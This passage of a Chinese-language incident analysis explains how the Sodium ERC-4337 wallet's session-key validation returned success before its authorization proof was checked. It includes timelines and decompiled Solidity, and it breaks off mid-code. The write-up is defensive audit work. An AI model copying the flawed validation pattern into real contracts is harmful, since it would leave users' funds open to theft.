+<p>大批用户是跟着游戏来的。2023 年 12 月 18 日，Lumiterra 宣布将于当周五（12 月 22 日）10:30 UTC+8 开主网 Beta 一测。社区教程写得很直白：Sodium 是 Lumiterra 团队自己做的 AA 钱包，打开 <a target="_blank" rel="noopener" href="https://wallet.sodiums.org/">wallet.sodiums.org</a> 用 Google 或 MetaMask 注册，再把 Arbitrum 上的 USDT 打进这个合约地址，才能进 Sosotribe、买部落、打游戏。链上数字与这条增长曲线对齐。按 EntryPoint 的 <code>AccountDeployed</code> 事件、过滤上述 Factory，Arbitrum 上一共出现 <strong>8,837</strong> 个 Sodium 钱包：2023 年 10–11 月还只有 32 个；12 月一个月就新增约 3,450 个；2024 年一季度再增约 3,220 个；二季度仍有约 1,931 个。到 2024 年 6 月底，累计已达约 8,633 个，占最终总量的 97.7%。这也解释了后文 7 月 13 日事件为什么会被外界叫成“Lumi Finance 被盗”——被搬走的 LUA &#x2F; LUAUSD 集中在这批游戏与 DeFi 用户的 Sodium 账户里，漏洞代码在钱包，不在 Lumi 的资金池。</p>
+<p>公开注册随后随游戏迁链而实质结束。2024 年 6 月 11 日，官方 SDK <code>@0xsodium/wallet</code> 发完最后一个版本 <code>v1.49.0</code>，此后再无更新。6 月 18 日前后，Ticker Logic 宣布 Lumiterra 从 Arbitrum 迁到 Ronin，7 月在 Ronin 开封闭测试，游戏内主钱包改为 Ronin Wallet。Sodium 的新开户随之断崖：2024 年三季度只剩 201 个新钱包，8–9 月合计 18 个，2024 年 9 月 22 日之后到攻击发生前，整条链上仅再出现 3 笔零星部署（2025 年 5 月、6 月各 1 笔，最后一笔在 2026 年 1 月 25 日 18:59 UTC，<a target="_blank" rel="noopener" href="https://arbiscan.io/tx/0x53f5ea8bf69d087b253092888e087ee9da5ad4a240d3455d2f8354c0af09ad2e">交易</a>）。2026 年 7 月 12 日攻击之后，同一 Factory 的新钱包部署为 <strong>0</strong>。登录页 <a target="_blank" rel="noopener" href="https://wallet.sodiums.org/">wallet.sodiums.org</a> 仍挂着 Google &#x2F; Web3 登录，但已经不是 Lumiterra 的主入口；从链上开户记录看，面向新用户的注册在迁链后就关掉了。关掉的是增量，不是存量：那 8,837 个已经部署的代理在创建时一次性写死实现合约地址，官方没有批量升级能力，漏洞版本因此一直留在链上。</p>
+<p>需要单独说清的一点是：后文分析的签名验证缺陷，从 2023 年 10 月 21 日第一份实现合约上链起就在字节码里。链上两份被用户实际使用的逻辑合约（8,626 个钱包指向 <code>0xb5bc46df04dee31d219e7664122e29eed9506b8b</code>，211 个指向 <code>0x46516e846ccba95fefc8da6a3cbab875367e5c46</code>）不是“旧洞 + 新补丁”，而是同一份漏洞源码的两次编译。产品活跃期大约是 2023 年 12 月至 2024 年 6 月；迁链之后钱包被冷落，但用户留在 EntryPoint 里的 gas 押金和账户里的 Lumi 资产没有自动消失。2026 年 7 月的连续攻击打的就是这批被留下的存量，细节见第 5 章。</p>
+<p>时间线可以收成下表：</p>
+<table>
+<thead>
+<tr>
+<th>时间</th>
+<th>事件</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>2022-11-25</td>
+<td><code>@0xsodium/wallet-contracts</code> 首次发布</td>
+</tr>
+<tr>
+<td>2022-12-27</td>
+<td><code>@0xsodium/wallet</code> 首次发布</td>
+</tr>
+<tr>
+<td>2023-02-22</td>
+<td>SDK 发到 <code>1.0.0</code></td>
+</tr>
+<tr>
+<td>2023-06-25 ~ 07-07</td>
+<td>ETHShanghai 黑客松；Sodium Wallet、Lumiterra 分获工具与游戏赛道第一名</td>
+</tr>
+<tr>
+<td>2023-07-17</td>
+<td>官方 Medium 公开 MPC + ERC-4337 产品定位</td>
+</tr>
+<tr>
+<td>2023-10-21</td>
+<td>Arbitrum 上部署实现合约、Factory、<code>SodiumAuth</code>；当日出现第一份用户钱包</td>
+</tr>
+<tr>
+<td>2023-12-22 前后</td>
+<td>Lumiterra 主网 Beta 一测，玩家用 Sodium 注册；当月新增约 3,450 个钱包</td>
+</tr>
+<tr>
+<td>2024-01 ~ 06</td>
+<td>二测、三测、四测带动开户；6 月底累计约 8,633 个钱包</td>
+</tr>
+<tr>
+<td>2024-06-11</td>
+<td>SDK 停在 <code>v1.49.0</code></td>
+</tr>
+<tr>
+<td>2024-06-18 前后</td>
+<td>Lumiterra 宣布迁往 Ronin，游戏主钱包改为 Ronin Wallet</td>
+</tr>
+<tr>
+<td>2024-09 之后</td>
+<td>Factory 几乎不再创建新钱包；公开注册实质关闭</td>
+</tr>
+<tr>
+<td>2026-01-25</td>
+<td>该 Factory 最后一笔用户钱包部署</td>
+</tr>
+<tr>
+<td>2026-07-12 ~ 08</td>
+<td>签名验证绕过被连续利用；攻击后 Factory 新部署为 0，合约未升级</td>
+</tr>
+</tbody></table>
+<h3 id="2-2-UserOperation"><a href="#2-2-UserOperation" class="headerlink" title="2.2 UserOperation"></a>2.2 UserOperation</h3><p><code>UserOperation</code> 是一个纯数据结构。在 EntryPoint v0.6 的实际接口中，字段定义如下；gas、Paymaster 数据和签名都属于调用方可提交的数据，账户必须在验证阶段独立判断其授权性：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br></pre></td><td class="code"><pre><span class="line">struct UserOperation &#123;</span><br><span class="line">    address sender;</span><br><span class="line">    uint256 nonce;</span><br><span class="line">    bytes initCode;</span><br><span class="line">    bytes callData;</span><br><span class="line">    uint256 callGasLimit;</span><br><span class="line">    uint256 verificationGasLimit;</span><br><span class="line">    uint256 preVerificationGas;</span><br><span class="line">    uint256 maxFeePerGas;</span><br><span class="line">    uint256 maxPriorityFeePerGas;</span><br><span class="line">    bytes paymasterAndData;</span><br><span class="line">    bytes signature;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<h3 id="2-3-Bundler"><a href="#2-3-Bundler" class="headerlink" title="2.3 Bundler"></a>2.3 Bundler</h3><p>智能合约账户无法发出普通以太坊交易。<code>Bundler</code> 收集用户签好的 <code>UserOperation</code>，先垫付真实链上 gas，将其打包成对 <code>EntryPoint</code> 的调用，再通过 <code>EntryPoint</code> 的结算机制收回 gas 成本和利润。</p>
+<p>ERC-4337 设想了一个类似交易池的公共 alt-mempool，Bundler 节点之间可以通过 P2P 协议广播操作。但生产环境几乎没有真正采用这一模式，现实中的 AA 钱包通常把 SDK 的 <code>eth_sendUserOperation</code> 请求直接发给固定 Bundler RPC。Sodium 固定使用自己运营的 <code>https://arbitrum-bundler.sodium.app</code>；其他项目也常接入 Pimlico、Alchemy Rundler、Stackup、Biconomy 等托管服务。所谓“mempool”往往只是单个 Bundler 的本地队列，而非任何节点都能对等接入的共享池。</p>
+<h3 id="2-4-EntryPoint-与验证阶段"><a href="#2-4-EntryPoint-与验证阶段" class="headerlink" title="2.4 EntryPoint 与验证阶段"></a>2.4 EntryPoint 与验证阶段</h3><p><code>EntryPoint</code> 是 ERC-4337 的核心单例合约，负责模拟、验证、执行并结算 <code>UserOperation</code>。Arbitrum 上的 EntryPoint 地址是 <a target="_blank" rel="noopener" href="https://arbiscan.io/address/0x5FF137D4b0FDCD49DcA30c7CF57E578a026d2789">0x5FF137D4b0FDCD49DcA30c7CF57E578a026d2789</a>。</p>
+<p><code>EntryPoint.handleOps(ops[], beneficiary)</code> 对调用者身份没有限制，任何 EOA 或合约都可调用，收款地址 <code>beneficiary</code> 也由调用者指定。EntryPoint 还维护一份“地址 → 押金余额”的账本：任何人可通过 <code>depositTo(address)</code> 为任意地址充值，并通过 <code>balanceOf(address)</code> 查询余额。</p>
+<p>对每个 <code>UserOperation</code>，EntryPoint 会发起两次独立的外部调用：</p>
+<ol>
+<li><strong>验证阶段</strong>：调用钱包的 <code>validateUserOp(userOp, userOpHash, missingAccountFunds)</code>。钱包自行判断操作是否有效，并在押金不足以覆盖 <code>requiredPrefund</code> 时，将差额 <code>missingAccountFunds</code> 转给 EntryPoint。</li>
+<li><strong>执行阶段</strong>：再次调用钱包，执行 <code>userOp.callData</code> 指定的业务逻辑。</li>
+</ol>
+<p>两阶段分离是理解本案的关键：<strong>验证阶段一旦通过并完成 gas 预付，转账就已真实发生，不会因执行阶段失败而自动撤销。</strong> 这是 ERC-4337 为保护已垫付 gas 的 Bundler 而设计的结算方式；否则账户可在执行阶段故意 revert 来赖账。</p>
+<p>EntryPoint 的账户预付调用顺序直接体现了这一点：它先调用账户的 <code>validateUserOp</code>，随后扣减账户 deposit；验证函数内发生的状态写入也处在同一笔交易中，只有后续触发 <code>AA24</code> 等全局回滚时才会撤销。</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line">uint256 missingAccountFunds = 0;</span><br><span class="line">if (paymaster == address(0)) &#123;</span><br><span class="line">    uint256 bal = balanceOf(sender);</span><br><span class="line">    missingAccountFunds = bal &gt; requiredPrefund ? 0 : requiredPrefund - bal;</span><br><span class="line">&#125;</span><br><span class="line">validationData = IAccount(sender).validateUserOp(</span><br><span class="line">    op, opInfo.userOpHash, missingAccountFunds</span><br><span class="line">);</span><br><span class="line">if (paymaster == address(0)) &#123;</span><br><span class="line">    uint256 deposit = deposits[sender].deposit;</span><br><span class="line">    if (requiredPrefund &gt; deposit) &#123;</span><br><span class="line">        revert FailedOp(opIndex, &quot;AA21 didn&#x27;t pay prefund&quot;);</span><br><span class="line">    &#125;</span><br><span class="line">    deposits[sender].deposit = uint112(deposit - requiredPrefund);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<h3 id="2-5-Paymaster"><a href="#2-5-Paymaster" class="headerlink" title="2.5 Paymaster"></a>2.5 Paymaster</h3><p>除 <code>sender</code> 自行承担费用外，ERC-4337 允许在 <code>paymasterAndData</code> 中指定 <code>Paymaster</code>。Paymaster 预先向 EntryPoint 存入押金，验证阶段通过 <code>validatePaymasterUserOp</code> 表示愿意代付，结算时从 Paymaster 的押金中扣款。</p>
+<p>钱包有时会在 <code>validateUserOp</code> 中加入与 Paymaster 协作的准备动作，例如授权代币扣款。Sodium 正是在这里额外加入了 <code>_approvePaymasterToken</code>。当 Sodium 在钱包授权有效性尚未成立时错误返回账户验证成功，这一“验证阶段衍生副作用”便成为 Lumi Finance 事件的直接资产出口。</p>
+<h3 id="2-6-Sodium-的签名、会话密钥与-authProof"><a href="#2-6-Sodium-的签名、会话密钥与-authProof" class="headerlink" title="2.6 Sodium 的签名、会话密钥与 _authProof"></a>2.6 Sodium 的签名、会话密钥与 _authProof</h3><p>正常发起操作时，Sodium 客户端构造 <code>UserOperation</code>、计算 <code>userOpHash</code>，再交给当前 signer 签名。这个 signer 可以是钱包用户，也可以是已登记且未过期的会话密钥。</p>
+<p>会话密钥相当于把部分签名权限临时交给另一个地址。它主要有三种来源：</p>
+<ol>
+<li><strong>客户端新生成的临时 EOA 密钥</strong>：在设备、dApp 或自动化服务中生成一对新私钥和地址，只把地址登记到钱包。这是最典型的会话密钥；</li>
+<li><strong>已有的 EOA 地址</strong>：技术上可以把现成 EOA 登记为会话密钥，但它与长期身份共用私钥，权限隔离通常不如临时生成的新密钥；</li>
+<li><strong>智能合约钱包地址</strong>：链上 <code>AddSession.sessionKey</code> 的类型只是 <code>address</code>，Sodium 没有限制它必须是 EOA，并且使用 <code>SignatureChecker</code> 兼容 ERC-1271，因此从合约实现看也可以登记多签钱包等合约地址。该地址必须经过正常 <code>_authProof</code> 授权，不能由当前调用者临时自选。</li>
+</ol>
+<p>ERC-1271 是“智能合约如何验证签名”的标准。EOA 可以通过 ECDSA 从签名恢复地址；智能合约没有一把与合约地址对应的私钥，因此由外部合约调用其 <code>isValidSignature(hash, signature)</code>，合约按自己的规则判断是否认可该签名。例如多签钱包可以检查若干签名成员的签名是否达到门限，达到后返回标准约定的有效签名标识 <code>0x1626ba7e</code>（ERC-1271 所称 magic value）。ERC-1271 证明的是“这个合约认可该签名”，并不自动证明“这个合约已被当前 Sodium 钱包授权”。</p>
+<p>这里所说的“客户端生成会话密钥”不是 Sodium 链上合约生成私钥。检查到的官方 SDK 在构造 UserOperation 时接收外部传入的 <code>ethers.Signer</code>，并要求 <code>AddSession.sessionKey == signer.getAddress()</code>；具体 signer 可以由更上层 App 新生成，也可以由调用方提供。<code>executeWithSodiumAuthSession</code> 最终会把 <code>AddSession</code> 中的 <code>sessionKey</code>、<code>sessionUniqueId</code> 和 <code>sessionExpires</code> 写入钱包存储。</p>
+<p>新增会话密钥会扩大后续可签名操作的主体，因此必须证明钱包用户确实同意登记这把特定密钥。<code>_authProof</code> 就是这项一次性授权凭证。钱包不解析其内部签名，而是将 <code>_authProof</code> 和本次 <code>AddSession</code> 的 EIP-712 <code>messageHash</code> 交给独立的 <code>SodiumAuth</code> 合约：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">interface ISodiumAuth &#123;</span><br><span class="line">    function verifyProof(</span><br><span class="line">        bytes32 messageHash,</span><br><span class="line">        bytes calldata proof</span><br><span class="line">    ) external view returns (bool currentOperators);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>proof 绑定 <code>sessionKey</code>、<code>sessionUniqueId</code> 与 <code>sessionExpires</code>；替换任一字段都会改变 <code>messageHash</code>，原 proof 不再适用。链上代码通过以下函数完成绑定和校验：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line">function validateAddSessionProof(</span><br><span class="line">    AddSession calldata _addSession,</span><br><span class="line">    bytes calldata _authProof</span><br><span class="line">) public view &#123;</span><br><span class="line">    require(_addSession.sessionExpires &gt; block.timestamp, &quot;SMAS05&quot;);</span><br><span class="line">    bytes32 dataHash = keccak256(</span><br><span class="line">        abi.encode(_ADD_SESSION_TYPEHASH, _addSession)</span><br><span class="line">    );</span><br><span class="line">    bytes32 messageHash = _hashTypedData(dataHash);</span><br><span class="line">    ISodiumAuth _auth = _readSodiumNetworkAuth();</span><br><span class="line">    _auth.verifyProof(messageHash, _authProof);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+
+<h3 id="2-7-MPC-签名与链上授权验证"><a href="#2-7-MPC-签名与链上授权验证" class="headerlink" title="2.7 MPC 签名与链上授权验证"></a>2.7 MPC 签名与链上授权验证</h3><p>要理解 Sodium 所称的 MPC 认证，需要先区分链下签名流程与链上授权验证两层。官方 <a target="_blank" rel="noopener" href="https://sodiums.gitbook.io/sodium-documentation/overview/sodium-network">Sodium Network 文档</a>称，Sodium 使用 MPC&#x2F;TSS 为验证节点分配签名份额，由 <code>sodiumheat</code> 生成 EIP-712 签名份额，并由 EVM 链上的合约验证 “MPC signatures”；<a target="_blank" rel="noopener" href="https://sodiums.gitbook.io/sodium-documentation/overview/key-management">Key Management 文档</a>也称，新设备登录时会在本地生成会话密钥，并将其公钥提交给 Sodium Network 进行去中心化身份认证和 MPC 签名。因此，本文在描述 Sodium 的业务授权体系时使用官方术语 <strong>MPC 签名</strong>或 <strong>MPC 授权</strong>。</p>
+<p>不过，官方术语不能替代对实际合约的描述。本报告通过反编译 <code>SodiumAuth</code> 能直接确认的是链上验证层：管理员调用 <code>transferOperatorship(operators, weights, threshold)</code> 配置一组 <code>operator</code>（链上授权签名方）、各自权重和通过门限，每次更新形成一个 epoch。合约验证的是一组 ECDSA 签名的恢复地址及累计权重；从链上行为看，可以把它理解为“带权多签”。至于这些链上签名是否由官方描述的 MPC&#x2F;TSS 流程产生，单凭链上代码无法独立证明。</p>
+<p>一次新增会话密钥授权的 proof 编码为 <code>abi.encode(operators, weights, threshold, signatures)</code>。验证过程如下：</p>
+<ol>
+<li>客户端为包含新会话密钥、唯一 ID 和过期时间的 <code>AddSession</code> 计算 EIP-712 <code>messageHash</code>；</li>
+<li>Sodium Network 的链下 MPC 认证流程为该哈希生成授权签名；在提交给合约的 proof 中表现为 operator 对同一哈希的 ECDSA 签名；</li>
+<li>客户端将 operator 列表、权重、门限和签名打包为 <code>_authProof</code>；</li>
+<li><code>SodiumAuth.verifyProof</code> 解码 proof，对每份签名执行 <code>ecrecover</code>，确认恢复地址属于对应 epoch 的 operator 集合，并累计其权重；</li>
+<li>累计权重达到门限，proof 才被接受；空 proof、编码错误、未登记 operator、签名不匹配或权重不足都会失败。</li>
+</ol>
+<p>链上 <code>SodiumAuth.verifyProof</code> 的实现（由字节码反编译还原）如下：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br></pre></td><td class="code"><pre><span class="line">function verifyProof(bytes32 messageHash, bytes calldata proof) external view returns (bool) &#123;</span><br><span class="line">    (address[] memory operators, uint256[] memory weights, uint256 threshold, bytes[] memory signatures)</span><br><span class="line">        = abi.decode(proof, (address[], uint256[], uint256, bytes[]));</span><br><span class="line"></span><br><span class="line">    bytes32 operatorsHash = keccak256(abi.encode(operators));</span><br><span class="line">    require(epochForHash[operatorsHash] != 0, &quot;InvalidOperators&quot;);</span><br><span class="line">    require(currentEpoch - epochForHash[operatorsHash] &lt; 16, &quot;InvalidOperators&quot;);</span><br><span class="line"></span><br><span class="line">    uint256 weightSum;</span><br><span class="line">    uint256 opIdx;</span><br><span class="line">    for (uint256 i = 0; i &lt; signatures.length; i++) &#123;</span><br><span class="line">        address signer = ecrecover(messageHash, /* v, r, s 从 signatures[i] 解出 */);</span><br><span class="line">        require(operators[opIdx] == signer, &quot;MalformedSigners&quot;);</span><br><span class="line">        weightSum += weights[opIdx];</span><br><span class="line">        opIdx++;</span><br><span class="line">        if (weightSum &gt;= threshold) &#123;</span><br><span class="line">            return currentEpoch == epochForHash[operatorsHash];</span><br><span class="line">        &#125;</span><br><span class="line">    &#125;</span><br><span class="line">    revert LowSignaturesWeight();</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>因此，用官方业务术语表达，特定 <code>AddSession</code> 必须获得 Sodium Network 的 <strong>MPC 签名授权</strong>；用链上可验证的实现术语表达，则是 <code>_authProof</code> 中有效 operator 签名的累计权重必须达到门限。链上代码无法证明这些 operator 在链下如何认证用户、由哪些实体运营，或它们是否以真正的 MPC 协议生成签名；这些属于官方文档所描述但本次链上审计无法独立验证的链下系统行为。</p>
+<p>从账户侧看，新增会话密钥的正常业务入口确实会先校验 proof，再写入 session；问题不在这一业务函数缺少校验，而在于它没有在此前的 <code>validateUserOp</code> 阶段执行：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br></pre></td><td class="code"><pre><span class="line">function executeWithSodiumAuthSession(</span><br><span class="line">    AddSession calldata _addSession,</span><br><span class="line">    bytes calldata _authProof,</span><br><span class="line">    Transaction[] calldata _txs</span><br><span class="line">) external &#123;</span><br><span class="line">    _requireFromEntryPoint();</span><br><span class="line">    validateAddSessionProof(_addSession, _authProof);</span><br><span class="line"></span><br><span class="line">    Session memory session = Session(&#123;</span><br><span class="line">        owner: _addSession.sessionKey,</span><br><span class="line">        uniqueId: _addSession.sessionUniqueId,</span><br><span class="line">        expires: _addSession.sessionExpires</span><br><span class="line">    &#125;);</span><br><span class="line">    internalAddOrUpdateSession(session);</span><br><span class="line">    _execute(_txs);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<h2 id="3-漏洞分析"><a href="#3-漏洞分析" class="headerlink" title="3. 漏洞分析"></a>3. 漏洞分析</h2><p>Sodium 的问题并不是没有验证签名，而是把“签名方认可这笔操作”误当成了“钱包认可这个签名方”。在进入具体代码前，需要先区分这两种不同的有效性。</p>
+<h3 id="3-1-正常情况下应该发生什么"><a href="#3-1-正常情况下应该发生什么" class="headerlink" title="3.1 正常情况下应该发生什么"></a>3.1 正常情况下应该发生什么</h3><h4 id="3-1-1-UserOperation-的生命周期"><a href="#3-1-1-UserOperation-的生命周期" class="headerlink" title="3.1.1 UserOperation 的生命周期"></a>3.1.1 UserOperation 的生命周期</h4><p>以一个新增会话密钥操作的UserOperation为例，下图展示了一个UserOperation从客户端生成，到 Bundler 提交、EntryPoint 验证与执行的完整过程：</p>
+<p><img src="/lab/sodium-erc4337/picture/3.1-%E6%AD%A3%E5%B8%B8%E6%B5%81%E7%A8%8B-%E9%AA%8C%E8%AF%81-%E6%89%A7%E8%A1%8C.png" alt="正常情况下 UserOperation 的验证执行流程"></p>
+<ol>
+<li>Sodium 客户端构造并签署 <code>UserOperation</code>。</li>
+<li>Sodium 钱包客户端将该<code>UserOperation</code>发送给指定 Bundler。</li>
+<li>Bundler 对操作进行模拟和基础检查；确认它可以被处理后，Bundler 将其打包进交易，并调用 EntryPoint 的 <code>handleOps()</code>。</li>
+<li>EntryPoint 先调用 Sodium 钱包的 <code>validateUserOp()</code>；账户返回 <code>validationData == 0</code> 后，EntryPoint 将其视为账户验证成功，再进入执行阶段调用 <code>userOp.callData</code> 指定的 <code>executeWithSodiumAuthSession</code>。</li>
+<li><code>executeWithSodiumAuthSession</code> 验证 <code>_authProof</code>，并在证明有效时将新的会话密钥写入账户存储。此后，该会话密钥才能在有效期和权限范围内签发新的 <code>UserOperation</code>。</li>
+</ol>
+<p>Bundler 负责提交，EntryPoint 负责协调验证、执行与结算，但“该不该信任这笔操作”最终由 Sodium 自己的验证逻辑决定。</p>
+<h4 id="3-1-2-新增会话密钥需要满足的两类验证"><a href="#3-1-2-新增会话密钥需要满足的两类验证" class="headerlink" title="3.1.2 新增会话密钥需要满足的两类验证"></a>3.1.2 新增会话密钥需要满足的两类验证</h4><p>对 Sodium 而言，新增 <code>sessionKey</code> 的 UserOperation 同时也是该密钥参与签署的第一笔操作。账户在返回 <code>validationData == 0</code> 之前，必须同时确认两类相互独立的有效性：<br><img src="/lab/sodium-erc4337/picture/3.1.2.png" alt="如何验证新增会话密钥"></p>
+<ol>
+<li><strong>签名有效性。</strong> UserOperation 签名证明签名方认可当前操作且内容未被篡改，<code>signer == sessionKey</code> 则把该认可绑定到待新增的密钥。对于由合约自行定义验证规则的签名，其“有效”具体能证明什么，还取决于该合约的验证策略，后文结合代码说明。</li>
+<li><strong>钱包授权有效性。</strong> 钱包用户或其信任的授权体系必须同意新增该 <code>sessionKey</code>。<code>validateAddSessionProof</code> 将 <code>sessionKey</code>、<code>sessionUniqueId</code> 和 <code>sessionExpires</code> 绑定进 <code>messageHash</code>，<code>SodiumAuth.verifyProof</code> 再核对 operator 签名及其权重门限，从而确认钱包对这次具体授权的认可（详见 2.7）。</li>
+</ol>
+<p>二者不能互相替代。待新增密钥可以认可自己构造的 UserOperation，但这不代表钱包已经同意授予它权限；完整验证必须同时确认新密钥对本次操作的认可，以及钱包既有授权体系对新增该密钥的批准。</p>
+<p>对 Biconomy、ZeroDev Kernel、Modular Account v1、v2 与 Nexus + SmartSession 的链上实现进行核验后发现，虽然它们的架构不同，但新增会话密钥时都遵循两个共同原则：批准必须来自钱包已有 owner 或其他可信授权根，并绑定本次变更的具体内容；决定账户是否认可 UserOperation 的授权检查，必须在返回 <code>validationData == 0</code> 之前完成（详见<a href="/lab/sodium-erc4337/aa-wallets/aa_wallets_session_key_correct_implementations.md">AA钱包分析</a>）。</p>
+<p>对 Sodium 而言，这两个原则约束的正是上述第二项——钱包授权验证。第一项所证明的新密钥控制关系不能替代这项授权；若将授权验证推迟到业务执行阶段，账户就可能在钱包尚未同意新增该密钥时被判定为验证成功。</p>
+<h3 id="3-2-关键代码"><a href="#3-2-关键代码" class="headerlink" title="3.2 关键代码"></a>3.2 关键代码</h3><p><img src="/lab/sodium-erc4337/picture/3.2-%E5%85%B3%E9%94%AE%E4%BB%A3%E7%A0%81.png" alt="错误的验证"></p>
+<p>对应 3.1.2 中的两类验证，需要先区分各段代码的局部职责，以及 <code>_validateSignature</code> 对这些检查的组合职责：</p>
+<ul>
+<li><code>checkValidSodiumSignature</code> 及其调用的 <code>SignatureChecker.isValidSignatureNow</code> 负责<strong>签名有效性</strong>：确认指定的 EOA 或 ERC-1271 合约是否认可当前 UserOperation 哈希。该函数正确完成了这一局部职责；</li>
+<li><code>sessionKey == signer</code> 负责<strong>字段绑定</strong>：确认待新增的 <code>sessionKey</code> 与签名侧确认的 <code>signer</code> 是同一地址。该比较本身也是正确的；</li>
+<li><code>validateAddSessionProof</code> 对 <code>_authProof</code> 的检查负责<strong>钱包授权有效性</strong>：确认 operator 门限体系是否同意把这个 <code>sessionKey</code> 授权给钱包。它在被调用时执行了这项检查；</li>
+<li><code>_validateSignature</code> 负责综合必要条件并返回最终的账户验证结果。返回 <code>0</code> 表示<strong>账户验证成功</strong>，这个结论本应建立在签名有效性、字段绑定和钱包授权有效性全部成立的基础上。</li>
+</ul>
+<p>因此，漏洞不在于上述某个签名原语或字段比较实现错误，而是验证流程的组合与阶段安排错误：Sodium 在账户验证阶段完成了签名有效性检查和字段绑定，却没有纳入真正负责钱包授权有效性的 <code>_authProof</code> 检查，仍然由 <code>_validateSignature</code> 返回了账户验证成功。下面从 UserOperation 的验证入口开始，逐段说明各部分如何完成自己的局部职责，以及组合关系在哪里失效。</p>
+<h4 id="3-2-1-UserOperation-验证入口"><a href="#3-2-1-UserOperation-验证入口" class="headerlink" title="3.2.1 UserOperation 验证入口"></a>3.2.1 UserOperation 验证入口</h4><p><img src="/lab/sodium-erc4337/picture/3.2.1.png" alt="UserOperation 验证入口"><br>EntryPoint 调用钱包的 <code>validateUserOp</code>。从 ERC-4337 接口看，账户是否认可该 UserOperation 由 <code>_validateSignature</code> 返回的 <code>validationData</code> 表示：返回 <code>0</code> 表示账户验证成功；返回 <code>1</code> 表示账户验证未通过，EntryPoint 会按签名错误处理。</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line">function validateUserOp(</span><br><span class="line">    UserOperation calldata userOp,</span><br><span class="line">    bytes32 userOpHash,</span><br><span class="line">    uint256 missingAccountFunds</span><br><span class="line">) external virtual override returns (uint256 validationData) &#123;</span><br><span class="line">    _requireFromEntryPoint();</span><br><span class="line">    validationData = _validateSignature(userOp, userOpHash);</span><br><span class="line">    _validateNonce(userOp.nonce);</span><br><span class="line">    _payPrefund(missingAccountFunds);</span><br><span class="line">    _approvePaymasterToken(userOp);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p><code>_validateSignature</code> 先解析 <code>methodId</code>，再把 <code>userOp.signature</code> 交给 <code>checkValidSodiumSignature</code> 完成签名有效性检查；若后者返回 <code>valid == false</code>，整笔 UserOperation 在此失败。签名有效性成立后，函数继续按 <code>methodId</code> 执行业务授权分支，并最终给出账户验证结果。本文关注的是 <code>executeWithSodiumAuthSession</code> 分支是否在返回 <code>validationData == 0</code>（账户验证成功）前完成了钱包授权有效性检查。</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br></pre></td><td class="code"><pre><span class="line">function _validateSignature(</span><br><span class="line">    UserOperation calldata userOp,</span><br><span class="line">    bytes32 userOpHash</span><br><span class="line">) internal override returns (uint256 validationData) &#123;</span><br><span class="line">    if (userOp.callData.length &lt; 4 || userOp.signature.length &lt; 22) &#123;</span><br><span class="line">        return 1;</span><br><span class="line">    &#125;</span><br><span class="line">    bytes4 methodId = bytes4(userOp.callData[0:4]);</span><br><span class="line">    bytes32 ethHash = ECDSA.toEthSignedMessageHash(userOpHash);</span><br><span class="line"></span><br><span class="line">    address signer;</span><br><span class="line">    bool valid;</span><br><span class="line">    (valid, signer, ) = 